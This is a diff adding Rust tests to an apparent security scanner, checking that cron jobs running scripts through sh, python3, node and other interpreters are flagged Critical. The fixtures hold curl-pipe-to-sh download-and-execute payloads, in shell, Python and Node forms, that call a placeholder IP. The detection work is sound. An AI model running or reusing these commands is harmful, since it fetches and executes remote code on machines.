@@ -183,3 +183,49 @@ fn a_shell_that_nothing_ties_to_the_connection_is_medium() {
     let report = cron_runs("node /opt/a.js", "/opt/a.js", script.as_bytes());
     assert_eq!(worst(&report, "/opt/a.js"), Some(Severity::Medium), "{:?}", shown(&report));
 }
+
+#[test]
+fn the_interpreter_in_the_command_decides_how_a_script_is_read() {
+    let shell = "curl -s http://203.0.113.9/a | sh\n";
+    let python = "import os\nos.system('curl -s http://203.0.113.9/a | sh')\n";
+    let node = "require('child_process').exec('curl -s http://203.0.113.9/a | sh');\n";
+    for (command, path, script) in [
+        ("sh /opt/x", "/opt/x", shell),
+        ("sh /opt/x.js", "/opt/x.js", shell),
+        ("sh /opt/x.php", "/opt/x.php", shell),
+        ("bash /opt/x.py", "/opt/x.py", shell),
+        ("timeout 60 /bin/sh -e /opt/x.js", "/opt/x.js", shell),
+        ("env A=b sh /opt/x.rb", "/opt/x.rb", shell),
+        (". /opt/x.js", "/opt/x.js", shell),
+        ("python3 /opt/x.sh", "/opt/x.sh", python),
+        ("python3.13 -u /opt/x", "/opt/x", python),
+        ("node /opt/x", "/opt/x", node),
+        // the first line names another interpreter, which is not the one that reads it
+        ("node /opt/x", "/opt/x", &format!("#!/bin/sh\n{node}")),
+        ("sh /opt/x.py", "/opt/x.py", &format!("#!/usr/bin/python3\n{shell}")),
+        // the same file started in two ways
+        ("/opt/x.js; sh /opt/x.js", "/opt/x.js", shell),
+    ] {
+        let report = cron_runs(command, path, script.as_bytes());
+        assert_eq!(worst(&report, path), Some(Severity::Critical), "{command}: {:?}", shown(&report));
+    }
+}
+
+#[test]
+fn a_script_that_a_script_gives_to_an_interpreter_is_read_by_it() {
+    for (line, path, script) in [
+        ("sh /opt/y.js", "/opt/y.js", "curl -s http://203.0.113.9/a | sh\n"),
+        ("exec python3 /opt/y.sh", "/opt/y.sh", "import os\nos.system('curl -s http://203.0.113.9/a | sh')\n"),
+    ] {
+        let dir = tempfile::tempdir().expect("tempdir");
+        let root = dir.path();
+        write(root, "/etc/passwd", b"root:x:0:0::/root:/bin/bash\n", 0o644);
+        write(root, "/var/lib/dpkg/info/base-passwd.list", b"/etc/passwd\n", 0o644);
+        write(root, "/etc/cron.d/job", b"* * * * * root /opt/a\n", 0o644);
+        write(root, "/opt/a", format!("#!/bin/sh\n{line}\n").as_bytes(), 0o755);
+        write(root, path, script.as_bytes(), 0o644);
+        let opts = ScanOptions { modules: vec![ModuleId::Persistence], ..ScanOptions::default() };
+        let report = run_scan(&SysRoot::new(root), &Config::default(), &opts, &|_| {});
+        assert_eq!(worst(&report, path), Some(Severity::Critical), "{line}: {:?}", shown(&report));
+    }
+}
